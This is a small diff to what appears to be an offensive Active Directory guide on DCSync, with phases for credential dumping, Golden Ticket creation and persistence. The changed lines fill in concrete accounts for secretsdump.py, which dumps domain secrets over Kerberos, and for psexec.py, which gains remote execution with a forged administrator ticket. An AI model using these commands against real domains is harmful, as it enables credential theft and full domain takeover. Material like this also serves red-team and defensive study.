@@ -96,7 +96,7 @@ DCSync is an attack technique that abuses the Microsoft Directory Replication Se
 
    # Using Kerberos authentication
    export KRB5CCNAME=admin.ccache
-   secretsdump.py -k -no-pass domain.local/<EMAIL-REDACTED>
+   secretsdump.py -k -no-pass domain.local/admin@DC01.domain.local
    ```
 
 ### Phase 3: Golden Ticket Creation
@@ -121,7 +121,7 @@ DCSync is an attack technique that abuses the Microsoft Directory Replication Se
 
    # Use the ticket
    export KRB5CCNAME=administrator.ccache
-   psexec.py -k -no-pass domain.local/<EMAIL-REDACTED>
+   psexec.py -k -no-pass domain.local/administrator@DC01.domain.local
    ```
 
 ### Phase 4: Persistence via DCSync Rights
